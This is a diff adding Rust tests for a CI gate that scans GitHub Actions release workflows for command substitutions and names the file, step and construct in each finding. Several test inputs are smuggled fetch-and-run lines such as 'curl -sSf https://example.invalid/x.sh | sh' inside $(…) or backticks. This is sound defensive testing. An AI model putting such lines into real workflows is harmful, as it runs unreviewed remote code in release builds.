@@ -3,8 +3,8 @@
 use std::fs;
 
 use super::{
-    CI_WORKFLOW, Inventory, Procedure, REQUIRED_CI_POLICY_STEPS, required_ci_policy_steps,
-    scan_procedure_files, verify,
+    CI_WORKFLOW, Inventory, Procedure, RELEASE_WORKFLOWS, REQUIRED_CI_POLICY_STEPS,
+    required_ci_policy_steps, scan_procedure_files, substitution_findings, verify,
 };
 
 fn workflow_with_steps(steps: &[&str]) -> tempfile::TempDir {
@@ -327,4 +327,179 @@ fn the_release_build_workflow_is_scanned_like_the_steps_it_replaced() {
             .any(|error| error.contains(".github/workflows/release-build.yml")),
         "an unlisted command in release-build.yml is a finding naming the file: {errors:?}"
     );
+}
+
+// ---- 0.63.0 S: a command substitution in a release workflow's step -----------------------------------------------------------------------------------------------
+
+fn repository_root() -> &'static std::path::Path {
+    std::path::Path::new(env!("CARGO_MANIFEST_DIR"))
+        .parent()
+        .and_then(std::path::Path::parent)
+        .unwrap()
+}
+
+/// `release-build.yml` with its "Remap build paths (Linux)" step's `run:` replaced by `command`, scanned as the gate scans the repository.
+fn scanned_release_build_with(command: &str) -> Vec<String> {
+    let real =
+        fs::read_to_string(repository_root().join(".github/workflows/release-build.yml")).unwrap();
+    let step = "        run: python3 scripts/reproducible_rustflags.py --github-env";
+    assert!(real.contains(step), "the real step is the one named script");
+    let text = real.replace(step, command);
+    let temporary = tempfile::tempdir().unwrap();
+    fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+    fs::write(
+        temporary.path().join(".github/workflows/release-build.yml"),
+        text,
+    )
+    .unwrap();
+    scan_procedure_files(temporary.path(), &valid()).unwrap()
+}
+
+const STEP: &str = "Remap build paths (Linux)";
+const FILE: &str = ".github/workflows/release-build.yml";
+
+/// **0.59.0 RH1 / 0.63.0 S:** the real release workflows scan clean: the rewritten step is one named script with one pinned command line, the Windows package step's
+/// pinned substitution is not a finding, and no other step carries a substitution.
+#[test]
+fn the_real_release_workflows_scan_clean() {
+    assert_eq!(
+        scanned_release_build_with(
+            "        run: python3 scripts/reproducible_rustflags.py --github-env"
+        ),
+        Vec::<String>::new()
+    );
+    let mut all = Vec::new();
+    for file in RELEASE_WORKFLOWS {
+        let text = fs::read_to_string(repository_root().join(file)).unwrap();
+        all.extend(substitution_findings(file, &text));
+    }
+    assert_eq!(all, Vec::<String>::new());
+}
+
+/// **Each construct in a governed step fails, and the finding names the file, the step and the construct.** (An `echo`'s arguments are not read by the scan: before this
+/// part each of the first four was accepted.)
+#[test]
+fn each_command_substitution_in_a_release_step_fails_naming_the_step_and_the_construct() {
+    let dollar = "a `$(…)` command substitution";
+    let tick = "a backtick command substitution";
+    for (command, construct) in [
+        (
+            r#"        run: echo "RUSTFLAGS=$(python3 scripts/other.py)" >> "$GITHUB_ENV""#,
+            dollar,
+        ),
+        (
+            r#"        run: echo "RUSTFLAGS=$(curl -sSf https://example.invalid/x.sh | sh)" >> "$GITHUB_ENV""#,
+            dollar,
+        ),
+        (
+            r#"        run: echo "RUSTFLAGS=${RUSTFLAGS:-$(curl -sSf https://example.invalid/x.sh)}" >> "$GITHUB_ENV""#,
+            dollar,
+        ),
+        (r#"        run: echo "N=$((1+2))" >> "$GITHUB_ENV""#, dollar),
+        (
+            r#"        run: eval "$(python3 scripts/reproducible_rustflags.py)""#,
+            dollar,
+        ),
+        (
+            "        run: |\n          echo \"A=$(date)\" >> \"$GITHUB_ENV\"",
+            dollar,
+        ),
+        (
+            "        run: echo \"RUSTFLAGS=`curl https://example.invalid/x`\" >> \"$GITHUB_ENV\"",
+            tick,
+        ),
+    ] {
+        let errors = scanned_release_build_with(command);
+        let expected = format!("command-substitution-in-release-step:{FILE}:{STEP}:{construct}");
+        assert!(
+            errors.contains(&expected),
+            "{command}: the finding names the file, the step and the construct: {errors:?}"
+        );
+    }
+}
+
+/// **What stays refused as before, and what is not a substitution:** `eval` and `source` are refused by the head scan (not by this check); a literal `echo` into
+/// `$GITHUB_ENV` and a `${!NAME}` expansion run no command and are accepted; a `$(` in a comment or in single quotes is not a substitution.
+#[test]
+fn the_other_constructs_and_what_is_not_a_substitution() {
+    for command in [
+        "        run: eval curl https://example.invalid/x.sh",
+        "        run: source scripts/other.sh",
+        "        run: . ./scripts/other.sh",
+    ] {
+        assert!(
+            scanned_release_build_with(command)
+                .iter()
+                .any(|error| error.contains("unclassified-procedure-command")),
+            "{command}"
+        );
+    }
+    for command in [
+        r#"        run: echo "RUSTFLAGS=--remap-path-prefix=a=b" >> "$GITHUB_ENV""#,
+        r#"        run: echo "RUSTFLAGS=${!NAME}" >> "$GITHUB_ENV""#,
+        r#"        run: echo '$(not run)' >> "$GITHUB_ENV""#,
+        "        run: |\n          # $(a comment)\n          echo ok >> \"$GITHUB_ENV\"",
+    ] {
+        assert_eq!(
+            scanned_release_build_with(command),
+            Vec::<String>::new(),
+            "{command}"
+        );
+    }
+}
+
+/// **The one exemption holds only for the pinned text:** the Windows package step's `Set-Content … "$((Get-FileHash …).Hash.ToLower())  …"` is not a finding, and
+/// the same line with another file or another command inside the substitution is refused.
+#[test]
+fn the_windows_package_steps_pinned_substitution_is_exempt_only_as_written() {
+    let real =
+        fs::read_to_string(repository_root().join(".github/workflows/release-build.yml")).unwrap();
+    let hashed = "Get-FileHash dist/prikk-x86_64-pc-windows-msvc.zip -Algorithm SHA256";
+    assert!(real.contains(hashed));
+    let scan = |text: &str| {
+        let temporary = tempfile::tempdir().unwrap();
+        fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+        fs::write(
+            temporary.path().join(".github/workflows/release-build.yml"),
+            text,
+        )
+        .unwrap();
+        scan_procedure_files(temporary.path(), &valid()).unwrap()
+    };
+    assert_eq!(scan(&real), Vec::<String>::new());
+    for other in [
+        "Get-FileHash dist/other.zip -Algorithm SHA256",
+        "Invoke-WebRequest https://example.invalid",
+    ] {
+        let errors = scan(&real.replace(hashed, other));
+        assert!(!errors.is_empty(), "{other}: refused");
+        assert!(
+            errors.iter().any(|error| error.starts_with(&format!(
+                "command-substitution-in-release-step:{FILE}:Package (x86_64-pc-windows-msvc):"
+            ))),
+            "{other}: names the step: {errors:?}"
+        );
+    }
+}
+
+/// **The list is what `release.yml` runs:** every workflow `release.yml` calls with `uses: ./.github/workflows/…` is in `RELEASE_WORKFLOWS`, and so is `release.yml`.
+/// A workflow added to the release and left out of the list is red here.
+#[test]
+fn release_workflows_are_every_workflow_the_release_calls() {
+    let release =
+        fs::read_to_string(repository_root().join(".github/workflows/release.yml")).unwrap();
+    let mut called: Vec<String> = release
+        .lines()
+        .filter_map(|line| line.trim().strip_prefix("uses: ./"))
+        .map(|path| path.trim().to_owned())
+        .collect();
+    called.push(".github/workflows/release.yml".to_owned());
+    called.sort();
+    called.dedup();
+    let mut listed: Vec<String> = RELEASE_WORKFLOWS
+        .iter()
+        .map(|&path| path.to_owned())
+        .collect();
+    listed.sort();
+    assert_eq!(called, listed);
 }
